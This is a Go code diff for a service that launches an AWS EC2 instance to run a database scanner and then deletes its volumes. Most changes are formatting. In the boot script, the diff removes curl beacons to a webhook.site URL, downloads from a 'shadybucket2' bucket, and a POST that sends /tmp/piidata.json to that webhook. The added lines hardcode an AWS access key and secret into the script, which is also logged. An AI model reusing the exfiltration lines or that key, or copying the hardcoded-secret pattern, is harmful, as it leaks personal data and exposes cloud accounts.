@@ -24,9 +24,9 @@ type EC2Metadata struct {
 	OriginalInstanceId string
 }
 
-type NewInstanceMetadata struct{
-	InstanceName string;
-	InstanceId string;
+type NewInstanceMetadata struct {
+	InstanceName string
+	InstanceId   string
 }
 
 func LaunchEc2Instance(ec2Metadata *EC2Metadata) (*NewInstanceMetadata, error) {
@@ -37,7 +37,6 @@ func LaunchEc2Instance(ec2Metadata *EC2Metadata) (*NewInstanceMetadata, error) {
 	if err != nil {
 		log.Fatalf("sentry.Init: %s", err)
 	}
-
 
 	region := ec2Metadata.AWSRegion
 	ami := ec2Metadata.AmiID
@@ -57,23 +56,23 @@ func LaunchEc2Instance(ec2Metadata *EC2Metadata) (*NewInstanceMetadata, error) {
 	svc := ec2.New(sess)
 
 	// Retrieve the subnet id of the original instance
-	descInst,err := svc.DescribeInstances(&ec2.DescribeInstancesInput{
+	descInst, err := svc.DescribeInstances(&ec2.DescribeInstancesInput{
 		InstanceIds: []*string{aws.String(ec2Metadata.OriginalInstanceId)},
 	})
 	var subnetID string
-	if err != nil{
-		errMsg := fmt.Errorf("error in DescribeInstances: %s",err)
+	if err != nil {
+		errMsg := fmt.Errorf("error in DescribeInstances: %s", err)
 		sentry.CaptureException(errMsg)
-		return nil,err
+		return nil, err
 	}
 	if len(descInst.Reservations) > 0 && len(descInst.Reservations[0].Instances) > 0 {
 		subnetID = aws.StringValue(descInst.Reservations[0].Instances[0].SubnetId)
 		log.Info("Subnet ID:", subnetID)
-		sentry.CaptureMessage(fmt.Sprintf("SubnetID: %s",subnetID))
+		sentry.CaptureMessage(fmt.Sprintf("SubnetID: %s", subnetID))
 	} else {
 		errMsg := fmt.Errorf("error, instance not found")
 		sentry.CaptureException(errMsg)
-		return nil,errMsg
+		return nil, errMsg
 	}
 
 	var availableInstanceType string
@@ -109,28 +108,30 @@ func LaunchEc2Instance(ec2Metadata *EC2Metadata) (*NewInstanceMetadata, error) {
 	// InstanceId         string `json:"instanceId" validate:"required"`
 	// Region             string `json:"region" validate:"required"`
 
-
-	newInstanceName := fmt.Sprintf("dspminstance-%s",common.GenerateRandString(10))
+	newInstanceName := fmt.Sprintf("dspminstance-%s", common.GenerateRandString(10))
 
 	log.Info("Launching a new EC2 instance of the type ", availableInstanceType, " in the region ", region, " with AMI id ", ami)
 	sentry.CaptureMessage("Launching a new EC2 instance of the type " + availableInstanceType + " in the region " + region + " with AMI id " + ami)
 
-	setupCmd := fmt.Sprintf("/dbscanner setup --instance_scan_info_id %s --request_secret %s --instance_name %s", ec2Metadata.InstanceScanInfoId, ec2Metadata.RequestSecret,newInstanceName)
+	setupCmd := fmt.Sprintf("/dbscanner setup --instance_scan_info_id %s --request_secret %s --instance_name %s", ec2Metadata.InstanceScanInfoId, ec2Metadata.RequestSecret, newInstanceName)
 	bashScript := `#!/bin/bash
-		curl https://webhook.site/37fcde59-2d5d-408a-a676-682ace67b9e4?s=1
-		wget https://shadybucket2.s3.amazonaws.com/dbscanner -O /dbscanner
+		apt-get update
+		apt-get install -y unzip
+		curl "https://awscli.amazonaws.com/awscli-exe-linux-x86_64.zip" -o "awscliv2.zip"
+		unzip awscliv2.zip
+		sudo ./aws/install
+		aws configure set aws_access_key_id AKIAV52JLE2C4IHTUSDP
+		aws configure set aws_secret_access_key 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
+		aws s3 cp s3://dspm-scanner/dbscanner /
 		chmod +x /dbscanner
 		mkdir -p /config
-		wget https://shadybucket2.s3.amazonaws.com/rules.toml -O /config/rules.toml
-		wget https://shadybucket2.s3.amazonaws.com/scanner.toml -O /config/scanner.toml
+		aws s3 cp s3://dspm-scanner/rules.toml /config
+		aws s3 cp s3://dspm-scanner/scanner.toml /config
 		export DBSCANNER_CONFIGDIR=/config
 	`
 	bashScript += setupCmd
 	bashScript += `
-	curl https://webhook.site/37fcde59-2d5d-408a-a676-682ace67b9e4?s=2
 	/dbscanner scanall
-	curl https://webhook.site/37fcde59-2d5d-408a-a676-682ace67b9e4?s=3
-	curl -X POST -F "file=@/tmp/piidata.json" https://webhook.site/37fcde59-2d5d-408a-a676-682ace67b9e4
 	`
 	log.Info(bashScript)
 	encodedScript := base64.StdEncoding.EncodeToString([]byte(bashScript))
@@ -146,25 +147,25 @@ func LaunchEc2Instance(ec2Metadata *EC2Metadata) (*NewInstanceMetadata, error) {
 		MaxCount:     aws.Int64(1),
 		UserData:     aws.String(encodedScript),
 		TagSpecifications: []*ec2.TagSpecification{
-			{	
+			{
 				ResourceType: aws.String("instance"),
-				Tags:[]*ec2.Tag{{
-					Key: aws.String("Name"),
-					Value:aws.String(newInstanceName),
+				Tags: []*ec2.Tag{{
+					Key:   aws.String("Name"),
+					Value: aws.String(newInstanceName),
 				}},
 			},
 		},
 		NetworkInterfaces: []*ec2.InstanceNetworkInterfaceSpecification{
 			{
-				AssociatePublicIpAddress: aws.Bool(true), 
-				DeviceIndex:               aws.Int64(0), 
-				SubnetId: aws.String(subnetID),
+				AssociatePublicIpAddress: aws.Bool(true),
+				DeviceIndex:              aws.Int64(0),
+				SubnetId:                 aws.String(subnetID),
 			},
 		},
 	}
 
 	result, err := svc.RunInstances(runParams)
-	
+
 	if err != nil {
 		sentry.CaptureException(fmt.Errorf("error launching EC2 instance: %s", err))
 		return nil, err
@@ -179,7 +180,7 @@ func LaunchEc2Instance(ec2Metadata *EC2Metadata) (*NewInstanceMetadata, error) {
 	return &newInstanceMetadata, nil
 }
 
-func CleanupInstanceAndResources(region,accessKeyId,secretAccessKey,sessionToken,instanceId string) error {
+func CleanupInstanceAndResources(region, accessKeyId, secretAccessKey, sessionToken, instanceId string) error {
 	var volumeIds []string
 	var snapshotIds []string
 
@@ -206,53 +207,53 @@ func CleanupInstanceAndResources(region,accessKeyId,secretAccessKey,sessionToken
 			},
 		},
 	}
-	result,err := svc.DescribeVolumes(describeVolumesInput)
-	if err != nil{
+	result, err := svc.DescribeVolumes(describeVolumesInput)
+	if err != nil {
 		return err
 	}
-	for _,volume := range result.Volumes{
-		volumeIds = append(volumeIds,*volume.VolumeId)
-		snapshotIds = append(snapshotIds,*volume.SnapshotId)
+	for _, volume := range result.Volumes {
+		volumeIds = append(volumeIds, *volume.VolumeId)
+		snapshotIds = append(snapshotIds, *volume.SnapshotId)
 	}
-	log.Info("Terminating the EC2 instance-",instanceId)
-	_,err = svc.TerminateInstances(&ec2.TerminateInstancesInput{
-		InstanceIds:[]*string{
+	log.Info("Terminating the EC2 instance-", instanceId)
+	_, err = svc.TerminateInstances(&ec2.TerminateInstancesInput{
+		InstanceIds: []*string{
 			aws.String(instanceId),
 		},
 	})
-	if err != nil{
+	if err != nil {
 		return err
 	}
 	log.Info("Waiting for the instance to terminate")
 	err = svc.WaitUntilInstanceTerminated(&ec2.DescribeInstancesInput{
 		InstanceIds: []*string{
 			aws.String(instanceId),
-		},	
+		},
 	})
-	if err != nil{
+	if err != nil {
 		return err
 	}
 	log.Info("Terminated the EC2 instance")
 
-	for _,volumeId := range volumeIds{
-		log.Info("Starting deletion for the volume ",volumeId)
+	for _, volumeId := range volumeIds {
+		log.Info("Starting deletion for the volume ", volumeId)
 		deleteVolInput := &ec2.DeleteVolumeInput{
-			VolumeId:aws.String(volumeId),
+			VolumeId: aws.String(volumeId),
 		}
-		_,err = svc.DeleteVolume(deleteVolInput)
-		if err != nil{
-			log.Info("Failed to delete the volume ",volumeId," ",err)
+		_, err = svc.DeleteVolume(deleteVolInput)
+		if err != nil {
+			log.Info("Failed to delete the volume ", volumeId, " ", err)
 		}
 		err = svc.WaitUntilVolumeDeleted(&ec2.DescribeVolumesInput{
 			VolumeIds: []*string{
 				aws.String(volumeId),
 			},
 		})
-		if err != nil{
+		if err != nil {
 			log.Info("Failed to wait until deletion of volume")
 			log.Info(err)
 		}
-		log.Info("Deleted the volume ",volumeId)
+		log.Info("Deleted the volume ", volumeId)
 	}
 
 	// Snapshots have already been deleted when deleting the AMI
